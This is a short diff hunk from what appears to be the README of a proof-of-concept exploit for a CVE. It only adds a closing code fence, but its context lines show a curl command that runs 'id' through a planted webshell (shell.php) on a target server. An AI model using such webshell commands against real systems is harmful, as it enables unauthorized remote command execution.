@@ -100,6 +100,7 @@ python3 cve_2025_69212_poc.py \
 After running the exploit with webshell command:
    ```bash
    curl "http://target:8081/files/shell.php?c=id"
+  ```
 
 ---
 
